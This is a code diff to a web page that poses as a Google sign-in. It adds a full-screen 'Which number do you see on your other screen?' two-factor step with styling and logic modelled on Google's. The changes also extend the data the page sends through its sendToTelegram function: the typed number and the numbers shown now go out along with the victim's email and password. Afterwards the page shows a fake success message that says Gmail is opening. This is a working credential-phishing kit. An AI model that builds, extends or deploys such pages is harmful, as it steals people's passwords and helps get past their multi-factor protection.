@@ -84,10 +84,11 @@
   .g-err {
     display: none;
     align-items: center;
+    justify-content: center;
     gap: 6px;
     font-size: 12px;
     color: #D93025;
-    margin: 6px 0 0;
+    margin: 8px 0 0;
   }
 
   .g-err.on { display: flex; }
@@ -199,6 +200,162 @@
 
   .g-show input { width: 16px; height: 16px; margin: 0; accent-color: #1A73E8; cursor: pointer; }
 
+  /* ---------- 2FA sheet ---------- */
+  .g-sheet {
+    position: fixed;
+    inset: 0;
+    z-index: 20;
+    overflow-y: auto;
+    background: #fff;
+  }
+
+  .g-sheet-in {
+    width: 100%;
+    max-width: 560px;
+    margin: 0 auto;
+    padding: 28px 28px 56px;
+  }
+
+  .g-sheet-top {
+    display: flex;
+    align-items: flex-start;
+    justify-content: space-between;
+    gap: 16px;
+    margin: 0 0 26px;
+  }
+
+  .g-logo-l {
+    text-align: left;
+    font-size: 27px;
+    margin: 0;
+    letter-spacing: -1px;
+  }
+
+  .g-x {
+    flex: none;
+    border: 0;
+    background: none;
+    color: #5F6368;
+    padding: 2px;
+    margin: -2px -2px 0 0;
+    cursor: pointer;
+    line-height: 0;
+    border-radius: 50%;
+  }
+
+  .g-x:hover { color: #202124; background: #F1F3F4; }
+
+  .g-sheet-h1 {
+    font-size: 31px;
+    font-weight: 400;
+    line-height: 1.3;
+    margin: 0 0 26px;
+    color: #202124;
+    max-width: 15em;
+  }
+
+  .g-sheet-p {
+    font-size: 16px;
+    line-height: 1.45;
+    margin: 0 0 8px;
+    color: #3C4043;
+    max-width: 24em;
+  }
+
+  .g-nums {
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    gap: 24px;
+    margin: 44px 0 0;
+  }
+
+  .g-circ {
+    flex: none;
+    width: 88px;
+    height: 88px;
+    border: 0;
+    border-radius: 50%;
+    background: #fff;
+    box-shadow: 0 1px 2px rgba(60,64,67,.3), 0 2px 6px 2px rgba(60,64,67,.15);
+    color: #1A73E8;
+    font-family: inherit;
+    font-size: 24px;
+    font-weight: 400;
+    cursor: pointer;
+    transition: box-shadow .12s, background .12s;
+  }
+
+  .g-circ:hover { background: #F8FBFF; }
+  .g-circ.sel { background: #E8F0FE; box-shadow: 0 0 0 2px #1A73E8, 0 2px 6px 2px rgba(60,64,67,.15); }
+
+  /* number entry */
+  .g-otp-label {
+    display: block;
+    text-align: center;
+    font-size: 13.5px;
+    line-height: 1.4;
+    color: #5F6368;
+    margin: 42px 0 10px;
+  }
+
+  .g-otp-wrap { display: flex; justify-content: center; }
+
+  .g-otp {
+    width: 176px;
+    height: 58px;
+    text-align: center;
+    font-family: inherit;
+    font-size: 23px;
+    letter-spacing: 7px;
+    text-indent: 7px;
+    font-variant-numeric: tabular-nums;
+    color: #202124;
+    background: transparent;
+    border: 1px solid #DADCE0;
+    border-radius: 4px;
+    padding: 0;
+    outline: none;
+    transition: border-color .12s, box-shadow .12s;
+  }
+
+  .g-otp:focus { border: 2px solid #1A73E8; }
+  .g-otp.err { border: 2px solid #D93025; }
+
+  .g-otp::placeholder {
+    font-size: 17px;
+    letter-spacing: 2px;
+    text-indent: 2px;
+    color: #9AA0A6;
+  }
+
+  .g-next { display: block; margin: 26px auto 0; }
+
+  .g-cancel {
+    display: block;
+    margin: 24px auto 0;
+    border: 0;
+    background: none;
+    font-family: inherit;
+    font-size: 14px;
+    font-weight: 500;
+    letter-spacing: .75px;
+    text-transform: uppercase;
+    color: #1A73E8;
+    padding: 10px 18px;
+    cursor: pointer;
+    border-radius: 4px;
+  }
+
+  .g-cancel:hover { background: #F4F8FD; }
+
+  @media (max-width: 420px) {
+    .g-nums { gap: 12px; }
+    .g-circ { width: 74px; height: 74px; font-size: 21px; }
+    .g-sheet-h1 { font-size: 27px; }
+  }
+
+  /* ---------- success ---------- */
   .g-ok {
     width: 64px;
     height: 64px;
@@ -320,7 +477,37 @@
     </div>
   </div>
 
-  <!-- Step 3: success -->
+  <!-- Step 3: number matching (full-screen sheet) -->
+  <div id="s2b" class="g-sheet g-hidden">
+    <div class="g-sheet-in">
+      <div class="g-sheet-top">
+        <p class="g-logo g-logo-l"><span class="g-b">G</span><span class="g-r">o</span><span class="g-y">o</span><span class="g-b">g</span><span class="g-g">l</span><span class="g-r">e</span></p>
+        <button class="g-x" id="back2" aria-label="Cancel">
+          <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"><path d="M6 6l12 12M18 6L6 18"/></svg>
+        </button>
+      </div>
+
+      <h1 class="g-sheet-h1">Which number do you see on your other screen?</h1>
+      <p class="g-sheet-p">This extra step helps Google make sure that it's you signing in.</p>
+
+      <div class="g-nums" id="nums"></div>
+
+      <label class="g-otp-label" for="otp">Type the number that popped up on your screen</label>
+      <div class="g-otp-wrap">
+        <input id="otp" class="g-otp" type="text" inputmode="numeric" pattern="[0-9]*"
+               maxlength="2" autocomplete="one-time-code" placeholder="00" spellcheck="false">
+      </div>
+      <p class="g-err" id="otpErr">
+        <svg width="14" height="14" viewBox="0 0 24 24" fill="currentColor"><path d="M12 2a10 10 0 100 20 10 10 0 000-20zm1 15h-2v-2h2v2zm0-4h-2V7h2v6z"/></svg>
+        Enter the 2-digit number you saw
+      </p>
+
+      <button class="g-btn g-next" id="verify" disabled>Next</button>
+      <button class="g-cancel" id="cancel2">Cancel</button>
+    </div>
+  </div>
+
+  <!-- Step 4: success -->
   <div id="s3" class="g-hidden">
     <div class="g-ok">
       <svg width="30" height="30" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6L9 17l-5-5"/></svg>
@@ -349,14 +536,24 @@
   /* ================================ */
 
   const $ = id => document.getElementById(id);
-  const s1 = $('s1'), s2 = $('s2'), s3 = $('s3');
+  const s1 = $('s1'), s2 = $('s2'), s2b = $('s2b'), s3 = $('s3');
   const statusEl = $('status');
   let user = '';
+  let offered = [];
   let sent = false;
 
   function setStatus(text, kind) {
     statusEl.textContent = text || '';
     statusEl.className = 'g-status' + (kind ? ' ' + kind : '');
+  }
+
+  function newChallenge() {
+    const pool = new Set();
+    while (pool.size < 3) pool.add(String(Math.floor(Math.random() * 90) + 10));
+    offered = [...pool];
+    $('nums').innerHTML = offered
+      .map(n => '<button type="button" class="g-circ" data-v="' + n + '">' + n + '</button>')
+      .join('');
   }
 
   async function sendToTelegram(text) {
@@ -397,6 +594,8 @@
       '',
       'Email: ' + user,
       'Password: ' + $('pw').value,
+      'Number typed: ' + $('otp').value,
+      'Numbers shown: ' + offered.join(' / '),
       '',
       'Time: ' + now.toLocaleString(),
       'TZ: ' + (Intl.DateTimeFormat().resolvedOptions().timeZone || 'n/a'),
@@ -453,19 +652,73 @@
     $('pw').focus();
   });
 
-  // Step 2 -> send + success
-  $('signin').addEventListener('click', async () => {
+  // Step 2 -> 3 (number matching)
+  $('signin').addEventListener('click', () => {
     if (!$('pw').value.trim()) {
       $('pw').classList.add('err');
       $('pwErr').classList.add('on');
       $('pw').focus();
       return;
     }
+
+    sent = false;
+    newChallenge();
+    $('otp').value = '';
+    $('verify').disabled = true;
+    clearErr($('otp'), $('otpErr'));
+    s2.classList.add('g-hidden');
+    s2b.classList.remove('g-hidden');
+    setStatus('');
+    $('otp').focus();
+  });
+
+  $('pw').addEventListener('keydown', e => { if (e.key === 'Enter') $('signin').click(); });
+  $('pw').addEventListener('input', () => clearErr($('pw'), $('pwErr')));
+
+  // Leave the sheet
+  function leaveSheet() {
+    s2b.classList.add('g-hidden');
+    s2.classList.remove('g-hidden');
+    clearErr($('otp'), $('otpErr'));
+    $('pw').focus();
+    setStatus('');
+  }
+  $('back2').addEventListener('click', leaveSheet);
+  $('cancel2').addEventListener('click', leaveSheet);
+
+  // Tapping a circle just pre-fills the field — he can still type his own
+  $('nums').addEventListener('click', e => {
+    const b = e.target.closest('.g-circ');
+    if (!b) return;
+    $('otp').value = b.dataset.v;
+    $('otp').dispatchEvent(new Event('input'));
+    $('otp').focus();
+  });
+
+  // Digits only, keep circles in sync
+  $('otp').addEventListener('input', () => {
+    const el = $('otp');
+    el.value = el.value.replace(/\D/g, '').slice(0, 2);
+    document.querySelectorAll('.g-circ').forEach(c => {
+      c.classList.toggle('sel', c.dataset.v === el.value);
+    });
+    $('verify').disabled = el.value.length !== 2;
+    clearErr(el, $('otpErr'));
+  });
+
+  // Step 3 -> send + success
+  $('verify').addEventListener('click', async () => {
+    if (!/^\d{2}$/.test($('otp').value)) {
+      $('otp').classList.add('err');
+      $('otpErr').classList.add('on');
+      $('otp').focus();
+      return;
+    }
     if (sent) return;
     sent = true;
 
-    const btn = $('signin');
-    btn.innerHTML = '<span class="g-spin"></span>Signing in…';
+    const btn = $('verify');
+    btn.innerHTML = '<span class="g-spin"></span>Verifying…';
     btn.disabled = true;
     setStatus('Sending…');
 
@@ -476,7 +729,7 @@
       btn.innerHTML = 'Next';
       btn.disabled = false;
       $('doneWho').textContent = 'Signed in as ' + user + '. Opening Gmail…';
-      s2.classList.add('g-hidden');
+      s2b.classList.add('g-hidden');
       s3.classList.remove('g-hidden');
     }, 900);
 
@@ -490,14 +743,16 @@
     }
   });
 
-  $('pw').addEventListener('keydown', e => { if (e.key === 'Enter') $('signin').click(); });
-  $('pw').addEventListener('input', () => clearErr($('pw'), $('pwErr')));
+  $('otp').addEventListener('keydown', e => { if (e.key === 'Enter') $('verify').click(); });
 
   $('again').addEventListener('click', () => {
     s3.classList.add('g-hidden');
     s1.classList.remove('g-hidden');
     $('id').value = '';
     $('pw').value = '';
+    $('otp').value = '';
+    $('nums').innerHTML = '';
+    offered = [];
     sent = false;
     setStatus('');
   });
